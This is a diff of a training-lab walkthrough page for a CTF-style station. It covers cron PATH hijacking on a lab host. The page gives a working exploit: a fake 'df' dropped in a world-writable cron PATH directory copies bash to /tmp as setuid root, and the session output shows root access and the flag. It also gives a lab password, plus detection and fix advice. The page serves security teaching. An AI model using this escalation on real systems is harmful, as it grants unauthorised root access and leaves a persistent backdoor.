@@ -1,86 +1,71 @@
 # C04 · Station B — Cron trigger · ★★☆☆
 
-> **Chapter:** [[Chapter-04-Overview]] · **Previous:** [[C04-Station-A-SUID-PATH]] · **Next:** [[C04-Station-C-Sudo-Wrapper-PATH]]
-> **Play it on:** `hollow-backup-01` (`target-cron`), not on the PATH host
-> **Full walkthrough:** [[C02-Station-D-Cron-PATH-Hijack]]
-> **In one line:** root's cron sets `PATH` so a writable directory is first, then calls `df`. Your `df` runs as root on the next minute.
+> **Chapter:** [[Chapter-04-Overview]] · **Next:** [[C04-Station-C-Sudo-Wrapper-PATH]]
+> **Host:** `hollow-backup-01` (`target-cron`) · **Target:** `/etc/cron.d/rtr-health` → `/usr/local/sbin/health-report.sh`
+> **The bug:** root's cron sets `PATH=/opt/maint/bin:…` with a writable dir first, and the job calls `df` by bare name.
 
-This station is already planted in Chapter 02. The page there is the long version.
+The cron face of PATH hijacking — you already ran it as [[C02-Station-D-Cron-PATH-Hijack]]; here it is the second PATH trigger. Play it on `target-cron`, not the ops host.
 
 ---
 
-## 1. Mission brief
-
-You never edit the cron script. The crontab already points `PATH` at a directory you can write, and the job calls `df` by name. You drop a file called `df` and wait for the tick.
-
-## 2. Recon
+## 1. Exploit — do this first
 
 ```bash
-ssh labuser1@target-cron    # password: password123
-cat /etc/cron.d/rtr-health
-ls -ld /opt/maint/bin
-grep df /usr/local/sbin/health-report.sh
-```
-
-You should see `PATH=/opt/maint/bin:/usr/bin:/bin` and a root job. `/opt/maint/bin` is writable. The script calls `df` with no slash.
-
-## 3. The flaw
-
-Cron does not use your login `PATH`. It uses the `PATH=` line in that cron file. The first directory on that line is mode `0777`. The short name `df` resolves there.
-
-## 4. The exploit — see it first
-
-```mermaid
-flowchart LR
-    A["<b>cron PATH</b><br/>/opt/maint/bin first"] --> B["<b>Your df</b><br/>copies bash to /tmp/rb"]
-    B --> C["<b>after the tick</b><br/>/tmp/rb -p"]
-    classDef attack fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
-    classDef root fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
-    class A,B attack
-    class C root
-```
-
-```bash
-cat > /opt/maint/bin/df << 'EOF'
-#!/bin/sh
-cp /bin/bash /tmp/rb
-chmod 6777 /tmp/rb
+labuser1@target-cron:~$ cat > /opt/maint/bin/df <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootbash && chmod 6777 /tmp/rootbash
 EOF
-chmod +x /opt/maint/bin/df
+labuser1@target-cron:~$ chmod +x /opt/maint/bin/df
+labuser1@target-cron:~$ # wait <=60s for the cron tick, then:
+labuser1@target-cron:~$ /tmp/rootbash -p
+rootbash-5.2# id
+uid=1001(labuser1) gid=1001(labuser1) euid=0(root) egid=0(root) groups=0(root),1001(labuser1)
+rootbash-5.2# cat /root/flag.txt
+R2R{cr0n_runs_what_you_can_wr1te_m1nd_the_perms}
 ```
 
-Wait up to a minute, then:
+| Token | What it does |
+|---|---|
+| `/opt/maint/bin/df` | your fake `df` in the `0777` dir cron searches first |
+| `cp /bin/bash /tmp/rootbash && chmod 6777` | the tick's shell dies with the job — stash a setuid-root bash that survives |
+| wait `<=60s` | the crontab is `* * * * *` — one run per minute |
+| `/tmp/rootbash -p` | run the setuid copy; `-p` keeps EUID 0 instead of dropping to your UID |
+
+---
+
+## 2. How you find it
 
 ```bash
-/tmp/rb -p
-cat /root/flag.txt
+labuser1@target-cron:~$ cat /etc/cron.d/rtr-health
+PATH=/opt/maint/bin:/usr/bin:/bin
+* * * * * root /usr/local/sbin/health-report.sh
+labuser1@target-cron:~$ grep df /usr/local/sbin/health-report.sh
+df -h > /var/log/rtr/disk.log 2>&1
+labuser1@target-cron:~$ ls -ld /opt/maint/bin
+drwxrwxrwx ... /opt/maint/bin
 ```
 
-The shell cron starts dies when the job exits. `/tmp/rb -p` is the shell that stays.
+Cron uses the crontab's `PATH=` line, not yours; its first directory is `0777` and the job's `df` has no slash.
 
-## 5. Why it works
+## 3. Why it works
 
-The job runs as root. Its shell searches the crontab `PATH`. Your `df` is executable and sits in the first directory, so it runs instead of `/usr/bin/df`.
+cron exports the crontab `PATH` into the root job. `df` is a bare name, so the shell runs the first `df` it finds — yours in `/opt/maint/bin`, as root. The full derivation and blue-team detail are on [[C02-Station-D-Cron-PATH-Hijack]].
 
-## 6. Pitfalls
+## 4. Pitfalls
 
-- The file must be named `df` and it must be executable.
-- Running it yourself proves the script works. It does not prove cron ran it. Wait for the tick, then check that `/tmp/rb` exists and is setuid.
-- A one-minute job is easy to miss if you only wait ten seconds.
+- Running your `df` by hand only proves the script works, not that cron ran it. Wait for the tick, then confirm `/tmp/rootbash` exists and is setuid.
+- A one-minute job is easy to miss if you wait ten seconds.
+- The file must be named `df` and be executable.
 
-## 7. Blue team: detect
+## 5. Detect & fix
 
-```bash
-grep PATH /etc/cron.d/* /etc/crontab
-find /opt/maint/bin -type f -ls
-```
+- **Detect:** review every `/etc/cron.d`/crontab `PATH=` line; a user-writable directory on it (especially first) is the finding. Recipes in [[Blue-Team-Playbook]].
+- **Fix:** keep cron `PATH` minimal and root-owned, and call `/usr/bin/df` by absolute path in the script. More in [[Blue-Team-Playbook]].
 
-A cron `PATH` whose first directory is writable is the finding. A surprise file named after a real command is the exploit in progress.
+## 6. What you learned
 
-## 8. Blue team: fix
+- The trigger moved from "you run it" to "root runs it on a clock"; the left-to-right `PATH` search is unchanged.
+- A setuid bash copy is how you keep root after a short-lived job exits.
+- Next, sudo tries to sanitize your `PATH` and still loses: [[C04-Station-C-Sudo-Wrapper-PATH]].
 
-Call `/usr/bin/df` in the script. Remove the writable directory from the cron `PATH`. `chmod 755` that directory and give it to root.
-
-## 9. What you learned
-
-The trigger changed from "you run the program" to "root runs it on a clock." The lookup did not change. Next, sudo, which tries to ignore your `PATH` and still loses: [[C04-Station-C-Sudo-Wrapper-PATH]].
+> Next: [[C04-Station-C-Sudo-Wrapper-PATH]] · Related: [[C02-Station-D-Cron-PATH-Hijack]] · [[Blue-Team-Playbook]]
